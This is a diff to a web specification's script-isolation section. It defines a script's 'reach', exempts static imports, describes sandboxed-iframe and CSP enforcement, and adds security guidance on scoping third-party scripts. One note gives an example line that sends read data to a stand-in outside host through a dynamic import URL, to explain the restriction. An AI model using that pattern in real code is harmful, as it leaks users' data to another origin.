@@ -1179,22 +1179,46 @@ from anything holding authority:
 * Realms have an opaque origin: no cookies, storage or other state of the
     client's, and requests that carry `Origin: null`, no credentials and no
     `Referer`.
-* Scripts' connections (<code>fetch()</code>, {{WebSocket}}, {{EventSource}}) are
-    limited to the resource's origin and the script's origin. Module imports
-    are not limited.
+* A script reaches only two origins, the resource's and its own: its
+    <dfn lt="reach|reaches">reach</dfn>. Connections (<code>fetch()</code>,
+    {{WebSocket}}, {{EventSource}}) and anything else its realm can request
+    go only to these, whatever redirects they meet.
+* Its static imports are the exception. Before running any of a script's
+    code, the user agent fetches its whole module graph, which can come from
+    any origin. From then on, module imports are limited to the script's
+    <a>reach</a> too, including any made while its modules are evaluated.
 * Neither connections nor module imports reach an address on a more private
     network than the resource came from (see [[#private-networks]]).
 * Capabilities and keys never enter a realm (see [[#capabilities]]).
 
 <div class="note">
+Static imports can come from anywhere because they can't leak anything:
+their URLs are fixed before the script sees any data. A dynamic import's URL
+can be made from what the script has read, so
+`import("https://elsewhere.example/?" + data)` is a request like any other. A
+script that loads modules from elsewhere imports them statically, or serves
+them from its own origin.
+</div>
+
+<div class="note">
 A browser-based user agent implements a realm as an `<iframe>` with
 `sandbox="allow-scripts"`, which gives it an opaque origin, connected to the
 user agent by a single {{MessagePort}}, and limits its requests with a
-Content Security Policy `connect-src` directive. It loads the frame with no
-referrer and gives it the script's URL as its base URL, so the script can't
-learn the embedding page's URL, and relative URLs resolve as in a worker. When ShadowRealm is
-available, it can serve instead, inside such a frame. A native user agent
-uses a separate JavaScript context or isolate per script.
+Content Security Policy that allows nothing but scripts and connections. It
+loads the frame with no referrer and gives it the script's URL as its base
+URL, so the script can't learn the embedding page's URL, and relative URLs
+resolve as in a worker.
+
+ECMAScript fetches and links a module graph before evaluating any of it, and
+then evaluates it in order. So the user agent imports the script after a
+module of its own, which adds a second policy, limiting scripts' origins too,
+before any of the script's code runs. A document can navigate itself, which a
+policy of its own doesn't stop, so the frame is inside another, whose
+`frame-src` does.
+
+When ShadowRealm is available, it can serve instead, inside such a frame. A
+native user agent uses a separate JavaScript context or isolate per script,
+and applies the same rule in its module loader.
 </div>
 
 A realm exposes the <a>Hypermap interface</a>, such as {{HypermapMap}} and
@@ -1674,10 +1698,23 @@ The `Biscuit` scheme name is provisional.
 The isolation in [[#script-isolation]] limits what a compromised or malicious
 script can do: it can read and change its own subtree, act within it through
 the user agent, navigating only with <a>use activation</a>, and make requests
-without credentials to the origins it is allowed to reach. It cannot read the
+without credentials to the origins in its <a>reach</a>. It cannot read the
 client's state, other scripts' state, or capabilities, and it cannot redirect
 a capability by changing its control's `href` or `method` (see
 [[#capabilities]]).
+
+A service doesn't need a policy of its own, such as a Content Security
+Policy, to use a script from another origin. But declaring a script does
+trust it with its node:
+
+* It can send anything in its subtree to its own origin. That is what a
+    script from another origin is usually for, and nothing can tell a use
+    that's wanted from one that isn't. So a service SHOULD declare scripts
+    from other origins on the smallest node that does the job, and not on one
+    whose subtree holds what that origin shouldn't see.
+* It can change its subtree, including the controls in it. A client that
+    then uses a control the script has changed follows it wherever it now
+    leads, taking the control's data along.
 
 Everything a realm sends to the user agent is untrusted, since a script can
 tamper with its own realm, including the channel the user agent gave it. User
